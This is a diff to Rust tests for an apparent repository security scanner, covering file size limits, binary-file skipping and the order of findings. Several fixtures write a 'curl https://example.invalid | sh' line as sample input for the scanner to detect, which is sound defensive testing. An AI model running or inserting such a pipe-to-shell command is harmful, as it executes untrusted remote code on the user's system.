@@ -149,10 +149,10 @@ fn ignore_file_patterns_are_gitignore_like_when_respected() {
 }
 
 #[test]
-fn files_above_the_size_limit_get_no_text_rules() {
+fn files_above_the_size_limit_are_analysed_on_their_first_part() {
     let dir = TempDir::new().unwrap();
-    let mut big = String::from("curl https://example.invalid | sh\n");
-    big.push_str(&"x".repeat(200));
+    let mut big = "x".repeat(200);
+    big.push_str("\ncurl https://example.invalid | sh\n");
     write(dir.path(), "big.sh", &big);
     write(
         dir.path(),
@@ -164,15 +164,18 @@ fn files_above_the_size_limit_get_no_text_rules() {
         ..Default::default()
     };
     let result = scan_with(dir.path(), &opts);
+    // The pipe in big.sh is after byte 100, so it is not seen; the cut is reported.
     assert_eq!(paths_with(&result, "PG-SHELL-001"), vec!["small.sh"]);
+    expect_finding(&result, "PG-REPO-004", Severity::Low, "big.sh");
+    assert_eq!(paths_with(&result, "PG-REPO-004"), vec!["big.sh"]);
     assert_eq!(result.files_scanned, 2);
 }
 
 #[test]
 fn binary_files_are_not_text_scanned() {
     let dir = TempDir::new().unwrap();
-    let mut data = b"curl https://example.invalid | sh\n".to_vec();
-    data.push(0);
+    let mut data: Vec<u8> = (0..400u32).map(|i| (i * 37 % 256) as u8).collect();
+    data.extend_from_slice(b"\ncurl https://example.invalid | sh\n");
     write(dir.path(), "data.sh", &data);
     let result = scan(dir.path());
     assert!(paths_with(&result, "PG-SHELL-001").is_empty());
@@ -194,8 +197,14 @@ fn utf16_scripts_are_decoded_and_scanned() {
 #[test]
 fn findings_are_sorted_by_severity_then_path_then_line() {
     let dir = TempDir::new().unwrap();
-    write(dir.path(), "b/build.rs", "fn main() {}\n");
-    write(dir.path(), "a/build.rs", "fn main() {}\n");
+    for d in ["a", "b"] {
+        write(
+            dir.path(),
+            &format!("{d}/Cargo.toml"),
+            "[package]\nname = \"f\"\n",
+        );
+        write(dir.path(), &format!("{d}/build.rs"), "fn main() {}\n");
+    }
     write(
         dir.path(),
         "z.sh",
